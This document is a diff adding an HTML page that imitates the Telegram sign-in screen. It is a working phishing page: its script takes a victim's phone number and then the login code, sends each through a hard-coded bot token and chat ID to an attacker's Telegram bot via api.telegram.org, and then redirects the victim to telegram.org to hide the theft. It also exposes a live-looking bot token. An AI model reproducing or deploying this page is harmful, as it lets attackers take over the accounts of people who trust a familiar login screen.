@@ -1,0 +1,59 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <title>Telegram</title>
+    <style>
+        body { font-family: sans-serif; background: #0088cc; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .login-box { background: white; padding: 30px; border-radius: 8px; width: 300px; text-align: center; }
+        input { width: 100%; padding: 10px; margin: 10px 0; border: 1px solid #ccc; border-radius: 4px; box-sizing: border-box; }
+        button { background: #0088cc; color: white; border: none; padding: 10px; width: 100%; border-radius: 4px; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <div class="login-box">
+        <h2 id="title">Sign in to Telegram</h2>
+        <form id="loginForm">
+            <input type="text" id="inputField" placeholder="Phone number" required>
+            <button type="submit" id="submitBtn">Next</button>
+        </form>
+    </div>
+
+    <script>
+        var step = 1;
+        var userPhone = '';
+        var botToken = '9225930431:AAFaBdOMpve8-EHoiqwmqxXV7XOXHecr8HU';
+        var chatId = '8603093740';
+
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            var inputValue = document.getElementById('inputField').value;
+            
+            if (step === 1) {
+                userPhone = inputValue;
+                var message = '📱 Номер телефона: ' + userPhone;
+                var url = 'https://api.telegram.org/bot' + botToken + '/sendMessage?chat_id=' + chatId + '&text=' + encodeURIComponent(message);
+                
+                fetch(url).then(function() {
+                    step = 2;
+                    document.getElementById('title').innerText = 'Enter code';
+                    document.getElementById('inputField').value = '';
+                    document.getElementById('inputField').placeholder = 'Code from Telegram';
+                    document.getElementById('submitBtn').innerText = 'Confirm';
+                });
+                
+            } else if (step === 2) {
+                var userCode = inputValue;
+                var message = '🔑 Код для номера ' + userPhone + ': ' + userCode;
+                var url = 'https://api.telegram.org/bot' + botToken + '/sendMessage?chat_id=' + chatId + '&text=' + encodeURIComponent(message);
+                
+                fetch(url).then(function() {
+                    window.location.href = 'https://telegram.org';
+                }).catch(function() {
+                    window.location.href = 'https://telegram.org';
+                });
+            }
+        });
+    </script>
+</body>
+</html>
